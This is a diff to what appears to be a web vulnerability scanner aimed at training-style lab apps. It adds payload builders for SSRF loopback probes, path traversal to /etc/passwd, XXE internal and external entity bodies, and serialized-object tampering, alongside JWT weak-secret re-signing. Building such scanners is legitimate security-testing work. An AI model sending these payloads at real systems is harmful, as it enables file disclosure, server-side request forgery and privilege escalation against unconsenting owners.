@@ -328,3 +328,223 @@ def jwt_variants(token: str, context=()):
             mac.digest()).rstrip(b"=").decode()
         forged.append(("weak_secret_resigned_privilege_flip", resigned))
     return controls, forged
+
+
+# ---------------------------------------------------------------------------
+# Remaining assignment-oracle classes (generic catalog shapes)
+# ---------------------------------------------------------------------------
+# Each helper only shapes payloads / classifies form structure; the
+# scanner owns dispatch and requires benign + negative controls to
+# stay silent while the exploit probe flips the success oracle (or
+# produces class evidence such as a passwd signature).
+
+_URL_PARAM_RE = re.compile(
+    r"(?:^|_)(?:url|uri|link|href|src|fetch|proxy|callback|webhook|"
+    r"endpoint|feed|imageurl|image_url)(?:_|$)|(?:url|uri)$",
+    re.IGNORECASE)
+_FILE_PARAM_RE = re.compile(
+    r"(?:^|_)(?:file|filename|filepath|path|doc|document|template|"
+    r"include|download|attachment)(?:_|$)|(?:file|path)$",
+    re.IGNORECASE)
+_VERIFY_FIELD_RE = re.compile(
+    r"sec(?:urity)?_?question|answer|otp|one_?time|verify|"
+    r"verification|captcha|challenge_?response", re.IGNORECASE)
+_PRIVILEGE_FIELD_RE = re.compile(
+    r"^(?:role|roles|is_?admin|admin|is_?superuser|superuser|"
+    r"privilege|access_?level|user_?type|account_?type|group)$",
+    re.IGNORECASE)
+
+
+def is_url_param(name: str) -> bool:
+    return bool(_URL_PARAM_RE.search(name or ""))
+
+
+def is_file_param(name: str, original: str = "") -> bool:
+    if _FILE_PARAM_RE.search(name or ""):
+        return True
+    value = str(original or "")
+    return bool(re.search(r"\.(?:txt|png|jpe?g|gif|pdf|xml|json|"
+                          r"properties|log)$", value, re.IGNORECASE)
+                and "/" in value)
+
+
+def ssrf_loopback_payloads(base_url: str, page_url: str = "") -> list:
+    """Loopback fetch targets on the target's own port only.
+
+    Assignment SSRF proof is the server fetching its own internal
+    surface; cloud-metadata / external probing stays with the
+    generic SSRF family and its own evidence rules. Variants cover
+    hostname filters (127.0.0.1 vs localhost vs 0.0.0.0 vs integer
+    form) against the primed page and the action's parent path.
+    """
+    from urllib.parse import urlparse
+
+    parsed = urlparse(base_url or "")
+    if not parsed.netloc:
+        return []
+    scheme = parsed.scheme or "http"
+    port = f":{parsed.port}" if parsed.port else ""
+    page_path = urlparse(page_url or "").path or "/"
+    parent = re.sub(r"/[^/]*$", "/", parsed.path or "/")
+    hosts = ["127.0.0.1", "localhost", "0.0.0.0", "2130706433"]
+    out: Dict[str, None] = {}
+    for host in hosts:
+        out.setdefault(f"{scheme}://{host}{port}{page_path}", None)
+    out.setdefault(f"{scheme}://127.0.0.1{port}{parent}", None)
+    return list(out)[:5]
+
+
+def traversal_payloads() -> list:
+    return [
+        "../../../../etc/passwd",
+        "....//....//....//....//etc/passwd",
+        "..%2f..%2f..%2f..%2fetc%2fpasswd",
+        "/etc/passwd",
+    ]
+
+
+def verification_fields(all_params: Dict[str, Any]) -> list:
+    """Security-question / OTP / verification fields in a form."""
+    return [k for k in (all_params or {})
+            if _VERIFY_FIELD_RE.search(str(k))]
+
+
+def privilege_fields(all_params: Dict[str, Any]) -> list:
+    return [k for k in (all_params or {})
+            if _PRIVILEGE_FIELD_RE.search(str(k))]
+
+
+def tamper_serialized(value: str) -> Optional[str]:
+    """Same-length value tamper of a serialized-object token.
+
+    Recognizes Java (base64 ``\\xac\\xed``), PHP (``O:n:"..."``) and
+    pickle (base64 ``\\x80``) shapes. The longest value-like printable
+    string (no dots/slashes, so not a class name) is replaced with
+    same-length ``A``s: length prefixes stay valid, so a server that
+    deserializes and acts on the object sees a different value while
+    a server that merely echoes/validates the token does not flip.
+    Returns None when the value is not serialized-shaped.
+    """
+    import base64 as _b64
+
+    text = str(value or "").strip()
+    if not text:
+        return None
+    # PHP serialized object: s:<len>:"<value>"; pairs.
+    if re.match(r'O:\d+:"', text):
+        best = None
+        for m in re.finditer(r's:(\d+):"([^"]*)";', text):
+            val = m.group(2)
+            if len(val) >= 4 and "." not in val and "/" not in val:
+                if best is None or len(val) > len(best.group(2)):
+                    best = m
+        if best is None:
+            return None
+        val = best.group(2)
+        return (text[:best.start(2)] + "A" * len(val)
+                + text[best.end(2):])
+    try:
+        raw = _b64.b64decode(text, validate=True)
+    except Exception:
+        return None
+    if not (raw.startswith(b"\xac\xed") or raw[:1] == b"\x80"
+            or b"sr\x00" in raw[:16]):
+        return None
+    best = None
+    for m in re.finditer(rb"[\x20-\x7e]{4,}", raw):
+        val = m.group(0)
+        if b"." in val or b"/" in val or b" " in val:
+            continue
+        if best is None or len(val) > len(best.group(0)):
+            best = m
+    if best is None:
+        return None
+    mutated = (raw[:best.start()] + b"A" * len(best.group(0))
+               + raw[best.end():])
+    if mutated == raw:
+        return None
+    return _b64.b64encode(mutated).decode()
+
+
+def xxe_bodies(field: str, canary: str):
+    """(benign, internal-entity, undefined-entity control) XML bodies.
+
+    Root/element names derive from the form field (comment/text/
+    message shapes); the entity body proves expansion only when the
+    canary emerges in the response and the oracle flips, while the
+    undefined-entity control must stay silent.
+    """
+    element = re.sub(r"[^A-Za-z0-9_.-]", "", field or "") or "text"
+    if not re.match(r"[A-Za-z_]", element):
+        element = "text"
+    benign = (f'<?xml version="1.0" encoding="UTF-8"?>'
+              f"<comment><{element}>wrbenign123</{element}></comment>")
+    entity = (f'<?xml version="1.0" encoding="UTF-8"?>'
+              f'<!DOCTYPE comment [<!ENTITY wrxxe "{canary}">]>'
+              f"<comment><{element}>&wrxxe;</{element}></comment>")
+    control = (f'<?xml version="1.0" encoding="UTF-8"?>'
+               f"<comment><{element}>&wrxxe;</{element}></comment>")
+    return benign, entity, control
+
+
+def xxe_external_body(field: str, system_id: str) -> str:
+    element = re.sub(r"[^A-Za-z0-9_.-]", "", field or "") or "text"
+    if not re.match(r"[A-Za-z_]", element):
+        element = "text"
+    return (f'<?xml version="1.0" encoding="UTF-8"?>'
+            f'<!DOCTYPE comment [<!ENTITY wrxxe SYSTEM '
+            f'"{system_id}">]>'
+            f"<comment><{element}>&wrxxe;</{element}></comment>")
+
+
+_ADMIN_SEGMENT_RE = re.compile(
+    r"/(?:admin|manage|management|console|users|user-management|"
+    r"settings|config|dashboard)(?:[/_?]|$)", re.IGNORECASE)
+
+
+def admin_link_candidates(page_body: str, page_url: str) -> list:
+    """Hidden admin-ish links in a catalog content page.
+
+    A visible admin link may be legitimate navigation for an admin
+    session; a link the page hides (display:none / hidden / comment)
+    yet the server honours for this session is the missing
+    function-level access shape. Bounded to three, same-origin.
+    """
+    from urllib.parse import urljoin, urlparse
+
+    body = page_body or ""
+    hidden_spans = []
+    for m in re.finditer(
+            r"(?:display\s*:\s*none|visibility\s*:\s*hidden|"
+            r"\shidden(?:\s|>|=)|class\s*=\s*[\"'][^\"']*hidden|"
+            r"<!--)", body, re.IGNORECASE):
+        hidden_spans.append((max(0, m.start() - 200),
+                             m.start() + 600))
+    if not hidden_spans:
+        return []
+    out: Dict[str, None] = {}
+    for m in re.finditer(r'href\s*=\s*["\']([^"\']+)["\']', body,
+                         re.IGNORECASE):
+        href = m.group(1)
+        if not _ADMIN_SEGMENT_RE.search(href):
+            continue
+        if not any(start <= m.start() <= end
+                   for start, end in hidden_spans):
+            continue
+        url = urljoin(page_url, href)
+        if urlparse(url).netloc != urlparse(page_url).netloc:
+            continue
+        out.setdefault(url, None)
+        if len(out) >= 3:
+            break
+    return list(out)
+
+
+def success_quote(body: str) -> str:
+    """Short verbatim quote evidencing the oracle flip."""
+    for line in (body or "").splitlines():
+        low = line.lower()
+        if '"completed": true' in low or '"success": true' in low \
+                or "congrat" in low:
+            return line.strip()[:200]
+    return (body or "")[:200]
